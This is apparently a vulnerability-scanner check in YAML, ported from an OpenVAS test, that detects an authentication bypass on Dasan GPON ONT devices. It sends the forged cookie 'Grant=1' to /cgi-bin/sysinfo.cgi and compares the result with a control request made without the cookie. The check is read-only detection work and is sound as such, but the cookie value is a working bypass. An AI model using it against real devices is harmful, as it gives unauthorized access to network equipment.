@@ -1,0 +1,96 @@
+# Dasan Networks GPON ONT devices — authentication bypass with a forged cookie (no CVE)
+#
+# The web interface of Dasan GPON ONT devices decides who is logged in from a cookie value the
+# client sets itself: a request carrying "Grant=1; Language=english; silverheader=3c" is served the
+# protected pages without a login, for example /cgi-bin/sysinfo.cgi.
+#
+# Detection (QoD 70): GET /cgi-bin/sysinfo.cgi with that cookie must answer 200 with the page title
+# "System Information" and the "lbl_version" label. Control: the same request without the cookie
+# must NOT return the page (a device that serves it to anyone is not reported). Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_dasan_gpon_ont_mult_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.106952, GPL-2.0-only).
+uid: cd7ba471-27c3-410d-944a-26a284c4299f
+name: "Dasan Networks GPON ONT web interface authentication bypass"
+description: |
+  Tests Dasan Networks GPON ONT devices for the authentication bypass in the web interface, which
+  trusts a cookie set by the client. The feed requests /cgi-bin/sysinfo.cgi with the cookie
+  "Grant=1; Language=english; silverheader=3c" and reports the vulnerability when a 200 reply shows
+  the System Information page (with its version label). The same request without the cookie must not
+  return that page, so a device that serves it to everyone is not reported. The request only reads
+  the system information page.
+cves: []
+severity: critical
+category: auth-bypass
+confidence_base: 0.30
+tags: [dasan, gpon, ont, auth-bypass, cookie]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.dasannetworks.com/"
+  # OpenVAS/Greenbone NASL 2017/gb_dasan_gpon_ont_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "/cgi-bin/sysinfo.cgi"
+    port: "{{port}}"
+    headers:
+      Cookie: "Grant=1; Language=english; silverheader=3c"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(probe.body) == "string" { probe.body } else { "" };
+      #{ ok: probe.status == 200 && stridx(b, "System Information") >= 0 && stridx(b, "lbl_version") >= 0 }
+    store_as: p
+
+  # Control: without the forged cookie the page must not be served.
+  - id: control
+    action: http_request
+    method: GET
+    path: "/cgi-bin/sysinfo.cgi"
+    port: "{{port}}"
+    condition: "p.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      #{ ok: p.ok && ctrl.status != 0 && stridx(b, "System Information") < 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Dasan Networks GPON ONT web interface authentication bypass"
+        description: "The /cgi-bin/sysinfo.cgi page of the device was served to a request that only carried the client-set cookie Grant=1, while the same request without the cookie was refused: the web interface trusts the client to say whether it is logged in, so anyone can open the protected pages."
+        remediation: "Apply the vendor firmware update that checks the session on the server, and do not expose the device web interface to untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET /cgi-bin/sysinfo.cgi with the cookie Grant=1 returned the System Information page; without the cookie it did not"
+      stop: true
